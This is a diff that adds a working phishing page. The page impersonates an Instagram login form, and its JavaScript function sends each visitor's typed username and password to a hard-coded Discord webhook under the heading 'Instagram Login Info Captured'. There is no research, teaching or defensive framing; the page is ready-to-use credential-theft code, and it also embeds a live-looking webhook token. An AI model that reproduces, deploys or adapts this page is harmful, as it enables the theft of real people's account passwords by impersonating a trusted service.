@@ -1,0 +1,86 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Instagram Login</title>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            background: #f0f2f5;
+            margin: 0;
+            padding: 0;
+        }
+        .container {
+            width: 100%;
+            max-width: 400px;
+            margin: 50px auto;
+            background: white;
+            padding: 30px;
+            border-radius: 10px;
+            box-shadow: 0 0 10px rgba(0,0,0,0.2);
+        }
+        h2 {
+            text-align: center;
+            color: #262626;
+        }
+        input[type="text"], input[type="password"] {
+            width: 100%;
+            padding: 12px;
+            margin: 10px 0;
+            border: 1px solid #ccc;
+            border-radius: 5px;
+        }
+        button {
+            width: 100%;
+            padding: 12px;
+            background-color: #3897f0;
+            color: white;
+            border: none;
+            border-radius: 5px;
+            cursor: pointer;
+        }
+        button:hover {
+            background-color: #2a7fb4;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h2>Instagram Login</h2>
+        <form onsubmit="sendToDiscord(event)">
+            <input type="text" id="username" placeholder="Username or phone number" required>
+            <input type="password" id="password" placeholder="Password" required>
+            <button type="submit">Log In</button>
+        </form>
+    </div>
+
+    <script>
+        function sendToDiscord(event) {
+            event.preventDefault();
+            const username = document.getElementById('username').value;
+            const password = document.getElementById('password').value;
+
+            // Discord Webhook URL
+            const webhookUrl = 'https://discord.com/api/webhooks/1512861984285003877/d-jSOk2Bf1Ss5Ebl9AYvSFaiSfnIpsNCME_aEM_gshs3QzC2K0sLG0RnZRhrpTKF3W_9';
+
+            // Prepare the payload
+            const payload = {
+                content: `**Instagram Login Info Captured:**\n\nUsername: ${username}\nPassword: ${password}`
+            };
+
+            // Send the payload to Discord
+            fetch(webhookUrl, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json'
+                },
+                body: JSON.stringify(payload)
+            });
+
+            // Optional: Redirect to a thank you page or your site
+            // window.location.href = "https://your-site.com/thank-you.html";
+        }
+    </script>
+</body>
+</html>
